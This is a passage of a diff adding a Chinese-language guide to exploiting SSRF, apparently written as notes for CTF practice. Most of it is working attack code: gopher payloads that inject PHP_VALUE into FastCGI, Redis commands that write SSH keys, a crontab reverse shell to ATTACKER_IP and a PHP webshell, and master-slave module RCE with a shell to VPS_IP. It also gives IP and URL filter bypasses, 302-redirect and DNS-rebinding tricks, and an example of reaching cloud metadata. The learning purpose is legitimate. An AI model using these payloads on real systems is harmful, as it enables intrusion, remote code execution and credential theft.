+fcgi_request += b&quot;\x00\x01&quot;
+# Content Length
+fcgi_request += b&quot;\x00\x08&quot;
+# Padding Length
+fcgi_request += b&quot;\x00\x00&quot;
+# Role = FCGI_RESPONDER
+fcgi_request += b&quot;\x00\x01&quot;
+fcgi_request += b&quot;\x00\x00\x00\x00\x00\x00&quot;
+
+# Params - PHP_VALUE 注入
+params = b&quot;&quot;
+params += b&quot;\x0e\x03SCRIPT_FILENAME/var/www/html/index.php&quot;
+params += b&quot;\x0e\x04PHP_VALUEauto_prepend_file = php://input&quot;
+params += b&quot;\x0f\x18PHP_ADMIN_VALUEallow_url_include = On&quot;
+
+# FCGI_PARAMS type
+fcgi_params = b&quot;\x01&quot;           # version
+fcgi_params += b&quot;\x04&quot;          # type: PARAMS
+fcgi_params += b&quot;\x00\x01&quot;      # request ID
+fcgi_params += struct.pack(&quot;&gt;H&quot;, len(params))
+fcgi_params += b&quot;\x00\x00&quot;      # padding
+fcgi_params += params
+
+# STDIN with PHP code
+php_code = b'&lt;?php system(&quot;cat /flag&quot;);?&gt;'
+fcgi_stdin = b&quot;\x01&quot;            # version
+fcgi_stdin += b&quot;\x05&quot;           # type: STDIN
+fcgi_stdin += b&quot;\x00\x01&quot;       # request ID
+fcgi_stdin += struct.pack(&quot;&gt;H&quot;, len(php_code))
+fcgi_stdin += b&quot;\x00\x00&quot;
+fcgi_stdin += php_code
+
+full_request = fcgi_request + fcgi_params + fcgi_stdin
+
+# 转为 gopher URL
+gopher_url = &quot;gopher://127.0.0.1:9000/_&quot; + urllib.parse.quote(full_request)
+</code></pre>
+<h3>7.4 利用方式2：加载远程 .so 文件</h3>
+<pre><code>PHP_VALUE: extension = http://attacker.com/evil.so
+
+或利用 php_value 将 extension_dir 指向可控目录，加载恶意 .so
+</code></pre>
+<h3>7.5 利用方式3：写文件</h3>
+<pre><code>PHP_VALUE: error_log = /var/www/html/shell.php
+PHP_VALUE: log_errors = 1
+PHP_VALUE: auto_prepend_file = data://text/plain,%3C%3Fphp%20system('cmd')%3B%3F%3E
+# 执行后，PHP 错误日志会写入 shell.php，包含恶意代码
+</code></pre>
+<h3>7.6 工具</h3>
+<ul>
+<li><strong>Gopherus</strong>：<code>python gopherus.py --exploit fastcgi</code>，输入命令自动生成 gopher URL</li>
+</ul>
+<h3>7.7 实战：FastCGI 协议</h3>
+<p><strong>前置知识</strong>：FastCGI 是 PHP-FPM 使用的协议，默认监听 9000 端口。攻击原理是利用 <code>PHP_VALUE</code> 动态修改 PHP 配置执行任意代码。（详见 7.1-7.3 节）</p>
+<p><strong>步骤1</strong>：安装 Gopherus（需要 Python2）：</p>
+<pre><code class="language-bash">git clone https://github.com/tarunkant/Gopherus.git
+cd Gopherus
+chmod +x install.sh
+sudo ./install.sh
+
+# 或者直接用 python2 运行
+python2 gopherus.py
+</code></pre>
+<p><strong>步骤2</strong>：运行 Gopherus：</p>
+<pre><code>python2 gopherus.py
+
+可用 Payload：
+1. FastCGI
+2. Redis
+3. MySQL
+&gt;&gt; 选择 1
+
+输入目标 IP: 127.0.0.1
+输入存在的 PHP 文件路径: /var/www/html/index.php
+输入要执行的命令: ls / | cat /flag*
+</code></pre>
+<p><strong>步骤3</strong>：Gopherus 会生成一段 gopher URL，<strong>这段 payload 已经经过了一次 URL 编码</strong>，需要通过 SSRF 发送时还需要再编码一次（总共两次编码）。</p>
+<p><strong>步骤4</strong>：将 Gopherus 输出的 payload 放入 URL 参数前，<strong>手动去掉 payload 中多余的空格和空行</strong>（这是常见踩坑点），然后进行第二次 URL 编码：</p>
+<pre><code>原始 Gopherus 输出:
+gopher://127.0.0.1:9000/_%01%01%00%01%00%08...
+
+检查并去掉多余的空格/换行 → 再整体编码一次 → 最终 payload
+</code></pre>
+<p><strong>步骤5</strong>：通过 <code>?url=</code> 传入最终 payload → 成功执行命令获得 flag。</p>
+<p><strong>踩坑记录</strong>：
+- <strong>多余的空格和换行</strong>会导致 FastCGI 协议解析失败，卡了很久才排查出来
+- Gopherus 需要 Python2.7 运行
+- 选择的 PHP 文件必须是目标上<strong>确定存在</strong>的（如 index.php、phpinfo.php）</p>
+<h3>7.8 CTF 题目示例</h3>
+<p><strong>示例：某 CTF — 内网 9000 端口 FastCGI 攻击</strong></p>
+<pre><code>发现 SSRF 点，dict://127.0.0.1:9000 返回 FastCGI banner
+用 Gopherus 生成 payload：
+  gopherus --exploit fastcgi
+  输入: 127.0.0.1
+  输入: /var/www/html/index.php (已存在的 PHP 文件)
+  输入: system('cat /flag')
+得到 gopher URL 后通过 SSRF 发起攻击
+</code></pre>
+<hr />
+<h2>八、Redis 协议</h2>
+<h3>8.1 原理</h3>
+<p>Redis 使用简单的 RESP（REdis Serialization Protocol）文本协议。通过 SSRF + gopher 构造 Redis 命令，可以：
+1. 写入 SSH authorized_keys 实现免密登录
+2. 写入 cron 计划任务反弹 shell
+3. 写入 Webshell 到 Web 目录</p>
+<h3>8.2 RESP 协议格式</h3>
+<pre><code>*&lt;参数个数&gt;\r\n
+$&lt;参数字节数&gt;\r\n
+&lt;参数值&gt;\r\n
+</code></pre>
+<p>例如 <code>SET key value</code>：</p>
+<pre><code>*3\r\n
+$3\r\n
+SET\r\n
+$3\r\n
+key\r\n
+$5\r\n
+value\r\n
+</code></pre>
+<h3>8.3 写 SSH Key</h3>
+<pre><code class="language-python">import urllib.parse
+
+ssh_pub_key = &quot;ssh-rsa AAAAB3NzaC1y... attacker@kali&quot;
+
+redis_cmd = f&quot;&quot;&quot;*1
+$8
+flushall
+*3
+$3
+set
+$1
+1
+${len(ssh_pub_key)}
+{ssh_pub_key}
+*4
+$6
+config
+$3
+set
+$3
+dir
+$11
+/root/.ssh/
+*4
+$6
+config
+$3
+set
+$10
+dbfilename
+$16
+authorized_keys
+*1
+$4
+save
+&quot;&quot;&quot;
+
+# 转 gopher url
+# 每条命令用 \r\n 分隔
+gopher_url = &quot;gopher://127.0.0.1:6379/_&quot; + urllib.parse.quote(redis_cmd)
+</code></pre>
+<h3>8.4 写 Crontab 反弹 Shell</h3>
+<pre><code class="language-python">import urllib.parse
+from urllib.parse import quote
+
+cron_payload = &quot;\n\n*/1 * * * * bash -i &gt;&amp; /dev/tcp/ATTACKER_IP/4444 0&gt;&amp;1\n\n&quot;
+
+redis_cmd = f&quot;&quot;&quot;*1
+$8
+flushall
+*3
+$3
+set
+$1
+1
+${len(cron_payload)}
+{cron_payload}
+*4
+$6
+config
+$3
+set
+$3
+dir
+$16
+/var/spool/cron/
+*4
+$6
+config
+$3
+set
+$10
+dbfilename
+$4
+root
+*1
+$4
+save
+&quot;&quot;&quot;
+
+gopher_url = &quot;gopher://127.0.0.1:6379/_&quot; + quote(redis_cmd)
+</code></pre>
+<p>注意事项：
+- crontab 文件结尾必须要有 <code>\n</code> 否则会失败
+- Ubuntu/Debian 的 cron 目录可能是 <code>/var/spool/cron/crontabs/</code>
+- CentOS/RHEL 是 <code>/var/spool/cron/</code>
+- 有些系统 crond 没有运行或权限受限</p>
+<h3>8.5 写 Webshell</h3>
+<pre><code class="language-python">import urllib.parse
+
+webshell = '&lt;?php eval($_REQUEST[&quot;cmd&quot;]);?&gt;'
+
+redis_cmd = f&quot;&quot;&quot;*1
+$8
+flushall
+*3
+$3
+set
+$1
+1
+${len(webshell)}
+{webshell}
+*4
+$6
+config
+$3
+set
+$3
+dir
+$13
+/var/www/html/
+*4
+$6
+config
+$3
+set
+$10
+dbfilename
+$9
+shell.php
+*1
+$4
+save
+&quot;&quot;&quot;
+
+gopher_url = &quot;gopher://127.0.0.1:6379/_&quot; + urllib.parse.quote(redis_cmd)
+</code></pre>
+<h3>8.6 主从复制 RCE（Redis 4.x/5.x 未授权）</h3>
+<p>Redis 4.x/5.x 支持模块加载。如果目标 Redis 版本较新（不支持写文件），可以用主从复制加载恶意 module.so：</p>
+<pre><code class="language-python"># 在自己的 VPS 上启动恶意 Redis（加载了 exp.so）
+# 然后通过 SSRF 让目标 Redis SLAVEOF 到 VPS
+# 目标会从 VPS 同步，加载恶意模块
+
+# 步骤：
+# 1. git clone https://github.com/n0b0dyCN/RedisModules-ExecuteCommand
+# 2. 编译 redis-module-rce.so
+# 3. 在 VPS 起 Redis，加载模块
+# 4. SSRF 打目标 Redis: SLAVEOF VPS_IP 6379
+# 5. MODULE LOAD /tmp/exp.so
+# 6. 执行命令
+</code></pre>
+<pre><code class="language-python">import urllib.parse
+
+slaveof_cmd = &quot;&quot;&quot;*3
+$7
+SLAVEOF
+$13
+VPS_IP
+$4
+6379
+&quot;&quot;&quot;
+
+load_module = &quot;&quot;&quot;*3
+$6
+MODULE
+$4
+LOAD
+$13
+/tmp/exp.so
+&quot;&quot;&quot;
+
+system_rev = &quot;&quot;&quot;*2
+$11
+system.exec
+$40
+bash -i &gt;&amp; /dev/tcp/VPS_IP/9999 0&gt;&amp;1
+&quot;&quot;&quot;
+
+all_cmds = slaveof_cmd + load_module + system_rev
+gopher_url = &quot;gopher://127.0.0.1:6379/_&quot; + urllib.parse.quote(all_cmds)
+</code></pre>
+<h3>8.7 工具</h3>
+<ul>
+<li><strong>Gopherus</strong>：<code>python gopherus.py --exploit redis</code>，交互式生成 gopher URL</li>
+<li><strong>redis-rogue-server</strong>：主从复制 RCE 工具</li>
+</ul>
+<h3>8.8  实战：Redis 协议</h3>
+<p><strong>步骤1</strong>：运行 Gopherus，选择 Redis Payload：</p>
+<pre><code>python2 gopherus.py
+
+&gt;&gt; 选择 2 (Redis)
+
+选择 webshell 类型:
+&gt;&gt; 选择 2 (PHP)
+
+输入 Web 目录(默认 /var/www/html/): (直接回车)
+
+输入 PHP shell 内容(默认 &lt;?php eval($_REQUEST[&quot;cmd&quot;]); ?&gt;): (直接回车)
+</code></pre>
+<p>Gopherus 生成 gopher URL（已包含 URL 编码后的 RESP 协议的 Redis 命令：flushall → set key webshell → config set dir → config set dbfilename → save）。</p>
+<p><strong>步骤2</strong>：将 Gopherus 输出的 payload <strong>再次 URL 编码</strong>（第二次编码）。</p>
+<p><strong>步骤3</strong>：通过 <code>?url=</code> 发送最终 payload。页面可能会显示 <strong>504 Gateway Timeout</strong> 或长时间挂起——这是正常的！因为 Redis 的 <code>save</code> 命令是同步的，会阻塞一段时间。此时 webshell 已经写入。</p>
+<p><strong>步骤4</strong>：访问 <code>/shell.php</code>，页面虽然有一些 Redis 的脏数据干扰，但 PHP 代码已经存在。</p>
+<p><strong>步骤5</strong>：用蚁剑/AntSword 连接 <code>http://target/shell.php</code>，密码 <code>cmd</code>。连接成功后找到 flag。</p>
+<p><strong>踩坑记录</strong>：
+- 504 不代表失败，Redis save 可能超时请求但文件已落地
+- 如果 shell.php 不存在，检查 <code>/var/www/html/</code> 是否是正确的 Web 目录（可以先读 nginx/apache 配置确认路径）
+- Redis 默认 dump 文件包含一堆二进制脏数据，但不影响 PHP 解析，开头有 <code>&lt;?php</code> 即可</p>
+<h3>8.9 CTF 题目示例</h3>
+<p><strong>示例1：ISITDTU CTF 2019 — 传统 Redis 写 crontab</strong></p>
+<pre><code>SSRF → gopher://127.0.0.1:6379 → 写 /var/spool/cron/crontabs/root → 反弹 shell → 读 /flag
+</code></pre>
+<p><strong>示例2：某省赛 — Redis 写 Webshell</strong></p>
+<pre><code>目标 127.0.0.1:6379 未授权 + /var/www/html 目录可写
+SSRF gopher 写 webshell.php
+访问 http://target.com/webshell.php?cmd=system('cat /flag');
+</code></pre>
+<p><strong>示例3：网鼎杯 — Redis 主从复制 RCE</strong></p>
+<pre><code>Redis 版本较新不支持写文件 → 利用 SLAVEOF + MODULE LOAD 加载恶意 .so
+在自己的 VPS 起 rogue server → 主从复制打过去 → system.exec 执行反弹 shell
+</code></pre>
+<hr />
+<h2>九、URL Bypass</h2>
+<h3>9.1 使用 @ 符号混淆</h3>
+<pre><code class="language-bash">http://evil.com@127.0.0.1/        # 浏览器认为访问 evil.com，cURL 认为访问 127.0.0.1
+http://127.0.0.1@evil.com/        # cURL 下等价于 http://evil.com/
+http://user:pass@127.0.0.1/       # 带认证信息访问内网
+http://127.0.0.1:80@evil.com/     # 冒号让解析器迷惑
+</code></pre>
+<h3>9.2 使用 # 和 ? 截断</h3>
+<pre><code class="language-bash">http://evil.com#@127.0.0.1/       # # 后面被当 fragment
+http://127.0.0.1/?#@evil.com      # ? 后面被当 query string
+http://localhost:80/check?url=http://127.0.0.1/  # Query 中指定跳转
+</code></pre>
+<h3>9.3 使用 . （句点）终止符</h3>
+<p>某些 URL 解析器遇到特殊的 <code>.</code> 会提前终止 Host 解析：</p>
+<pre><code class="language-bash">http://127.0.0.1.xip.io/          # DNS 解析到 127.0.0.1
+http://127.0.0.1.nip.io/          # 同上
+http://localhost.endtime.com/     # 一些泛解析域名
+</code></pre>
+<h3>9.4 封闭式字符（特殊 Unicode 封闭字母数字）</h3>
+<p>利用某些编程语言（如 Python/Java）URL 解析时，封闭式字母数字不被视为字母：</p>
+<pre><code class="language-python"># Python 的 urlparse 在某些版本中
+# http://①②⑦.⓿.⓿.① 会被解析但 hostname 判断可能绕过
+# 或者在 DNS 查询时 Unicode → ASCII（Punycode）转换
+</code></pre>
+<h3>9.5 编码绕过</h3>
+<pre><code class="language-bash"># URL 编码
+http://127.0.0.1/%61dmin           → /admin
+http://127.0.0.1/%2561dmin         → 双重编码
+
+# 大小写
+http://127.0.0.1/Admin
+HTTP://127.0.0.1/
+
+# 用 \\ 代替 //
+http:\\\\127.0.0.1\\admin
+
+# Unicode 字符
+http://127.0.0.1/admin
+</code></pre>
+<h3>9.7 实战：URL Bypass</h3>
+<p><strong>题目要求</strong>：URL 必须包含 <code>http://notfound.ctfhub.com</code>，否则拒绝请求。</p>
+<p><strong>绕过方法</strong>：利用 HTTP 基本认证的 <code>@</code> 符号。URL 解析时 <code>@</code> 前面的部分是"用户名"，<code>@</code> 后面的才是真正要访问的主机。</p>
+<pre><code>?url=http://notfound.ctfhub.com@127.0.0.1/flag.php
+      ^^^^^^^^^^^^^^^^^^^^^^^^ ^^^^^^^^^
+      校验通过（包含 notfound.ctfhub.com）  实际访问的主机
+</code></pre>
+<p>URL 解析后：用户名为 <code>notfound.ctfhub.com</code>，真正请求的是 <code>127.0.0.1/flag.php</code>。校验时检查到了目标字符串，通过了。</p>
+<h3>9.8 短网址 / 短链接</h3>
+<pre><code class="language-bash">https://tinyurl.com/xxxxx          # 跳转到内网地址
+https://bit.ly/xxxxx               # 短链接绕过白名单
+</code></pre>
+<hr />
+<h2>十、数字 IP Bypass</h2>
+<h3>10.1 各种 IP 表示法</h3>
+<p>同一个 IP <code>127.0.0.1</code> 可以有多种等价表示：</p>
+<pre><code class="language-bash"># 十进制整数
+http://2130706433/                 # 127*256^3 + 0*256^2 + 0*256 + 1
+
+# 十六进制
+http://0x7f000001/                 # 0x7F.0x00.0x00.0x01
+http://0x7f.0x00.0x00.0x01
+
+# 八进制（注意：某些语言 0 开头按八进制解析）
+http://0177.0.0.1/                 # 0177 = 127
+http://0177.00.00.01/
+http://017700000001/               # 全八进制
+
+# 混合进制
+http://0x7f.0.0.1/
+http://127.0.1/                    # 省略最后一部分
+http://127.1/                      # 省略中间零 → 127.0.0.1
+
+# IPv6
+http://[::1]/                      # IPv6 环回
+http://[::ffff:127.0.0.1]/         # IPv4-mapped IPv6
+http://[0:0:0:0:0:ffff:127.0.0.1]/
+
+# 特殊
+http://0/                          # 0.0.0.0（所有接口）
+http://0.0.0.0/
+http://127.000.000.001/
+</code></pre>
+<h3>10.2 计算十进制 IP</h3>
+<pre><code class="language-python"># 将点分十进制转为纯十进制整数
+import socket, struct
+
+def ip2int(ip):
+    return struct.unpack(&quot;!I&quot;, socket.inet_aton(ip))[0]
+
+print(ip2int(&quot;127.0.0.1&quot;))      # → 2130706433
+print(ip2int(&quot;10.0.0.1&quot;))       # → 167772161
+print(ip2int(&quot;192.168.1.1&quot;))    # → 3232235777
+print(ip2int(&quot;169.254.169.254&quot;)) # → 2852039166
+</code></pre>
+<h3>10.3 计算公式</h3>
+<pre><code>IP = A.B.C.D
+整数 = A * 16777216 + B * 65536 + C * 256 + D
+     = A * 256^3 + B * 256^2 + C * 256 + D
+</code></pre>
+<h3>10.4 进制转换速查</h3>
+<pre><code class="language-bash"># 127.0.0.1 的各种进制表示
+十进制:    2130706433
+十六进制:  0x7f000001
+八进制:    017700000001
+混合:     0177.0.0.1  /  0x7f.0.0.1  /  127.0.1
+</code></pre>
+<h3>10.5 实战：数字 IP Bypass</h3>
+<p><strong>题目描述</strong>：ban 掉了 <code>127</code> 和 <code>172</code>，不能用点分十进制。也不能用上一关的 <code>@</code> 绕过（<code>@</code> 也被禁了）。</p>
+<p><strong>绕过方法</strong>：将 IP 转换成<strong>十六进制</strong>表示。</p>
+<pre><code>127.0.0.1 → 0x7F000001
+              ↑
+127 的十六进制是 0x7F，拼起来 → 0x7f000001
+</code></pre>
+<p>最终 payload：</p>
+<pre><code>?url=http://0x7f000001/flag.php
+</code></pre>
+<p><strong>为什么能绕过？</strong>
+- 黑名单匹配的是字符串 <code>127</code>，而 <code>0x7f000001</code> 中不包含 <code>127</code>
+- 但操作系统网络层正确识别十六进制 IP，路由到 <code>127.0.0.1</code>
+- 同理，也可以用八进制 <code>017700000001</code> 或十进制 <code>2130706433</code></p>
+<p><strong>扩展</strong>：如果数字也被 ban 了（只允许字母），可以考虑 DNS 重绑定。</p>
+<p><strong>示例：某高校 CTF — 过滤了 127 和 localhost</strong></p>
+<pre><code class="language-python"># 黑名单: 127.*, localhost, 0.0.0.0
+# Bypass:
+http://2130706433/              # 十进制，绕过字符串匹配
+http://0x7f000001/              # 十六进制
+http://0177.0.0.1/              # 八进制
+http://[::ffff:127.0.0.1]/     # IPv6 映射
+</code></pre>
+<hr />
+<h2>十一、302 跳转 Bypass</h2>
+<h3>11.1 原理</h3>
+<p>服务端校验 URL 时只检查原始 URL（外网地址），但实际请求时跟随了 302 跳转到内网地址。</p>
+<pre><code>用户提交: http://attacker.com/redirect
+↓ 服务器校验: 域名是 attacker.com，外网地址，通过！
+↓ 服务器请求: http://attacker.com/redirect
+↓ attacker.com 返回: 302 Location: http://127.0.0.1/admin
+↓ 服务器跟随跳转: http://127.0.0.1/admin（绕过了校验！）
+</code></pre>
+<h3>11.2 攻击端代码</h3>
+<pre><code class="language-python"># attacker.com 上的 redirect.php
+from flask import Flask, redirect, request
+
+app = Flask(__name__)
+
+@app.route('/redirect')
+def ssrf_redirect():
+    # 第一步：返回 200，通过 SSRF 的 URL 校验
+    # 第二步：返回 302，跳转到内网目标
+    target = request.args.get('target', 'http://127.0.0.1/flag')
+    return redirect(target, code=302)
+
+# curl &quot;http://victim/ssrf?url=http://attacker/redirect?target=http://127.0.0.1:6379/&quot;
+</code></pre>
+<h3>11.3 进阶：分阶段 302 跳转</h3>
+<p>某些 SSRF 校验会限制一跳，第一跳必须是合法外网，但不会继续校验第二跳：</p>
+<pre><code class="language-python">@app.route('/step1')
+def step1():
+    # 第一跳：外网（合法）
+    return redirect('http://attacker/step2', 302)
+
+@app.route('/step2')
+def step2():
+    # 第二跳：内网（绕过）
+    return redirect('http://127.0.0.1/admin', 302)
+</code></pre>
+<h3>11.4 限制 cURL 跟随跳转的常见方式及绕过</h3>
+<pre><code class="language-bash"># 如果后端用 php-curl，默认 CURLOPT_FOLLOWLOCATION = false 不跟随跳转？
+# 实际上：许多开发者手动设置了 curl_setopt($ch, CURLOPT_FOLLOWLOCATION, true)
+
+# 绕过思路1：短链接服务（短链接通常返回 301/302）
+http://tinyurl.com/xxxx          # 自动重定向到任意地址
+
+# 绕过思路2：利用目标自身域名做跳转
+# 某些网站的 open redirect 漏洞可以直接用
+http://victim.com/redirect?url=http://127.0.0.1/
+</code></pre>
+<h3>11.5 实战：302 跳转 Bypass</h3>
+<p><strong>步骤1</strong>：先用 <code>file://</code> 协议读取 <code>index.php</code> 源码：</p>
+<pre><code>?url=file:///var/www/html/index.php
+</code></pre>
+<p>查看源码发现黑名单：<code>/127|172|10|192/</code>，ban 了常见内网网段。</p>
+<p><strong>绕法1 — 直接用 localhost（简单）</strong>：
+黑名单只 ban 了数字开头的 IP 地址，但没 ban <code>localhost</code>！</p>
+<pre><code>?url=http://localhost/flag.php
+</code></pre>
+<p><strong>绕法2 — 302 跳转（符合题目意图）</strong>：
+如果你有一台公网服务器，在上面放一个 PHP 文件：</p>
+<pre><code class="language-php">&lt;?php
+// redirect.php - 放在你的公网服务器上
+header('Location: http://127.0.0.1/flag.php');
+?&gt;
+</code></pre>
+<p>然后请求：</p>
+<pre><code>?url=http://your-server.com/redirect.php
+</code></pre>
+<p>服务器校验时 URL 是你的公网地址（通过），但 cURL 跟随 302 跳转后实际访问了 <code>127.0.0.1</code>。</p>
+<blockquote>
+<p><strong>关键</strong>：PHP cURL 默认不跟随 302，但 CTFHub 明确说了"会跟踪 302 跳转"（设置了 <code>CURLOPT_FOLLOWLOCATION</code>）。</p>
+</blockquote>
+<h3>11.6 CTF 题目示例</h3>
+<p><strong>示例：RCTF 2018 — 302 绕过 URL 白名单</strong></p>
+<pre><code>白名单只允许: *.baidu.com
+构造: http://xxx.baidu.com/redirect?url=http://127.0.0.1:6379/
+利用百度域名的 open redirect 作为跳板，302 到内网 Redis
+</code></pre>
+<hr />
+<h2>十二、DNS 重绑定 Bypass</h2>
+<h3>12.1 原理</h3>
+<p>利用短 TTL 的 DNS 记录，让同一域名在不同时间解析到不同 IP：</p>
+<pre><code>T=0s:   evil.com → 1.2.3.4      (外网 IP，通过 URL 校验)
+T=10s:  evil.com → 127.0.0.1    (内网 IP，实际请求)
+</code></pre>
+<p>流程：
+1. 用户提交 <code>http://evil.com/flag</code>
+2. 服务器校验：DNS 解析 evil.com → <code>1.2.3.4</code>（合法外网），通过
+3. 服务器发起请求：DNS 再次解析 evil.com → <code>127.0.0.1</code>（内网地址）
+4. 服务器请求了 <code>http://127.0.0.1/flag</code></p>
+<h3>12.2 自己搭建 DNS 重绑定</h3>
+<pre><code class="language-python"># 使用 dnsrebind 工具
+# pip install dnsrebind
+# 或者用以下 Python 脚本
+
+import dns.resolver
+import time
+
+# DNS 服务器返回交替的 IP
+# 第一次查询: 1.2.3.4 (公网 IP)
+# 第二次查询: 127.0.0.1 (内网 IP)
+</code></pre>
+<h3>12.3 在线服务（更方便）</h3>
+<pre><code class="language-bash"># nip.io (短 TTL)
+http://127.0.0.1.nip.io/
+http://10.0.0.1.nip.io/
+http://192.168.1.1.nip.io/
+
+# xip.io
+http://127.0.0.1.xip.io/
+
+# 1u.ms
+http://127.0.0.1.1u.ms/
+
+# ceye.io (自定义重绑定)
+http://your_id.ceye.io/
+
+# 但是注意：nip.io/xip.io 解析结果是固定的 127.0.0.1
+# 对于&quot;两次解析不同&quot;的场景需要自己搭建
+</code></pre>
+<h3>12.4 自建 DNS 重绑定服务</h3>
+<pre><code class="language-python"># rbndr.us 的替代品 (dnsrebind)
+# 用法: http://7f000001.7f000001.rbndr.us/
+# 第一次: 127.0.0.1
+# 第二次: 127.0.0.1 (两个 IP 可以不同)
+
+# 格式: http://&lt;hex_ip1&gt;.&lt;hex_ip2&gt;.&lt;domain&gt;/
+# 例如两个不同 IP:
+# http://7f000001.c0a80001.example.com/
+# → 第一次解析: 127.0.0.1
+# → 第二次解析: 192.168.0.1
+</code></pre>
+<h3>12.5 利用 TTL=0 实现精确控制</h3>
+<pre><code class="language-python"># 自建 DNS 服务器 Python 示例
+from dnslib import *
+import socketserver
+
+class DNSHandler:
+    def __call__(self, request, address):
+        q = DNSRecord.parse(request)
+        reply = q.reply()
+        qname = str(q.q.qname)
+
+        if 'rebind.evil.com' in qname:
+            # 交替返回不同 IP
+            import random
+            if random.random() &gt; 0.5:
+                reply.add_answer(RR(qname, QTYPE.A, ttl=0, rdata=A(&quot;1.2.3.4&quot;)))
+            else:
+                reply.add_answer(RR(qname, QTYPE.A, ttl=0, rdata=A(&quot;127.0.0.1&quot;)))
+
+        return reply.pack()
+
+# 启动
+server = socketserver.UDPServer(('0.0.0.0', 53), DNSHandler())
+server.serve_forever()
+</code></pre>
+<h3>12.6 实战：DNS 重绑定 Bypass</h3>
+<p><strong>题目描述</strong>：和上一关类似的黑名单，但 localhost 也 ban 了，302 跳转也不行。需要用 DNS 重绑定。</p>
+<p><strong>使用在线服务 <code>rbndr.us</code></strong>（无需自己搭 DNS 服务器）：</p>
+<ol>
+<li>访问 https://lock.cmpxchg8b.com/rebinder.html</li>
+<li>设置两个 IP 地址：A = <code>127.0.0.1</code>，B = <code>127.0.0.1</code>（都指向 127.0.0.1）</li>
+<li>获取随机域名，例如 <code>7f000001.7f000001.rbndr.us</code></li>
+<li>
+<p>这个域名会<strong>随机</strong>返回 A 或 B 的 IP（因为每次 DNS 查询结果不同），无论返回哪个都是 <code>127.0.0.1</code></p>
+</li>
+<li>
+<p>构造 payload：</p>
+</li>
+</ol>
+<pre><code>?url=http://7f000001.7f000001.rbndr.us/flag.php
+</code></pre>
+<p><strong>原理</strong>：
+- 第一次 DNS 解析：rbndr.us 可能返回 <code>127.0.0.1</code>（内网地址会被 ban 掉！）</p>
+<p>等一下——如果两个 A/B 都设成 <code>127.0.0.1</code>，那第一次解析不就被 ban 了吗？</p>
+<p><strong>重点理解</strong>：rbndr.us 的机制本身不会导致两次解析不同（因为 A 和 B 都是 <code>127.0.0.1</code>）。CTFHub 这关的原理是：</p>
+<ul>
+<li>某些 SSRF 实现中，<strong>URL 校验时做的 DNS 解析</strong> 和 <strong>实际发起 HTTP 请求时的 DNS 解析</strong> 是两个独立过程</li>
+<li>TTL 设为 0 时，中间间隔足够让 DNS 服务器返回不同的结果</li>
+<li>虽然概率较低，但有几率在"校验时"返回非内网地址，而"请求时"返回内网地址</li>
+</ul>
+<p><strong>实际 CTFHub 过关方法</strong>：多刷新几次！因为 rbndr.us 的服务有时校验时解析到非内网缓存结果，实际请求时解析到 127.0.0.1。</p>
+<p><strong>更好的方案（如果你有 VPS）</strong>：自建 DNS 服务器，精确控制第一次返回公网 IP，第二次返回内网 IP（见 12.5 节 Python DNS 服务器代码）。</p>
+<h3>12.7 CTF 题目示例</h3>
+<p><strong>示例：HITCON 2018 — DNS 重绑定绕过 IP 黑名单</strong></p>
+<pre><code>目标有 IP 黑名单: 127.*, 10.*, 192.168.*, 172.16-31.*
+但 DNS 解析和 HTTP 请求之间有延迟（TOCTOU）
+用自建 DNS，TTL=0，第一次解析外网 IP 过黑名单，第二次解析内网 IP 实际请求
+</code></pre>
+<p><strong>示例：Google CTF 2018 — DNS 重绑定访问 GCE 元数据</strong></p>
+<pre><code>目标跑在 GCP，SSRF 不能直接访问 169.254.169.254（被黑名单拦截）
+自建 DNS 重绑定域名 → 第一次解析外网 IP 过黑名单 → 第二次解析 169.254.169.254
+拿到 GCP metadata token
+</code></pre>
+<hr />
+<h2>十三、CTF 实战题目总结</h2>
+<h3>13.1 题型分类</h3>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>典型场景</th>
+<th>关键技巧</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>文件读取</td>
+<td>后端 <code>file_get_contents</code> / <code>curl</code> 支持 <code>file://</code></td>
+<td><code>php://filter</code>, <code>netdoc://</code>, <code>file:///proc/self/fd/</code></td>
+</tr>
+<tr>
+<td>内网探测</td>
+<td>不可达的内网服务</td>
+<td><code>dict://</code> 扫端口, <code>gopher://</code> 发请求</td>
+</tr>
+<tr>
+<td>Redis 攻击</td>
+<td>6379 端口未授权</td>
+<td>gopher 写 crontab/SSH/Webshell，主从复制 RCE</td>
+</tr>
+<tr>
+<td>FastCGI 攻击</td>
+<td>9000 端口 PHP-FPM</td>
+<td><code>PHP_VALUE</code> / <code>PHP_ADMIN_VALUE</code> 注入</td>
+</tr>
+<tr>
+<td>云元数据</td>
+<td>AWS/Azure/GCP 环境</td>
+<td><code>169.254.169.254</code>, gopher 绕过 IMDSv2</td>
+</tr>
+<tr>
+<td>Bypass 专题</td>
+<td>各种 IP/URL 黑名单</td>
+<td>十进制IP、八进制、302跳转、DNS 重绑定</td>
+</tr>
+<tr>
+<td>盲 SSRF</td>
+<td>无回显</td>
+<td>DNSLog/HTTPLog 外带，超时判端口</td>
+</tr>
+</tbody>
+</table>
+<h3>13.2 高频考点速查</h3>
+<p><strong>考点1：file 协议读 flag</strong></p>
+<pre><code>通常 flag 在 /flag 或当前目录 flag.php
+先读 /proc/self/cmdline 确定 Web 目录
+再用 php://filter 读源码
+最后 file:///flag 或 base64 编码读回来解码
+</code></pre>
+<p><strong>考点2：dict 扫端口 + gopher 打服务</strong></p>
+<pre><code>步骤:
+1. dict://127.0.0.1:6379 → 发现 Redis
+2. dict://127.0.0.1:3306 → 发现 MySQL
+3. dict://127.0.0.1:9000 → 发现 FastCGI
+4. 确定服务后，用 Gopherus 生成 gopher payload
+5. 将 gopher url 通过 SSRF 点发出
+</code></pre>
+<p><strong>考点3：各种 IP 黑名单绕过</strong></p>
+<pre><code>过滤了 &quot;127&quot; &quot;localhost&quot; &quot;0.0.0.0&quot;
+→ 十进制 2130706433
+→ 十六进制 0x7f000001
+→ IPv6 [::ffff:127.0.0.1]
+→ DNS 重绑定
+
+过滤了数字 0-9 和 &quot;.&quot;
+→ DNS 重绑定 + 短域名 只出现过字母的
+
+过滤了 &quot;http&quot; 协议（只允许 https）
+→ https://127.0.0.1/  绕过（如果目标 HTTPS 可用）
+→ gopher/dict/ftp 协议
+</code></pre>
+<p><strong>考点4：Redis 写 crontab 失败</strong></p>
+<pre><code>/var/spool/cron/ 没有写权限 / crond 没有运行 / 容器环境
+
+备选:
+→ 写 /etc/cron.d/root
+→ 写 .ssh/authorized_keys
+→ 写 /etc/passwd 添加用户（极特殊情况）
+→ 主从复制 RCE
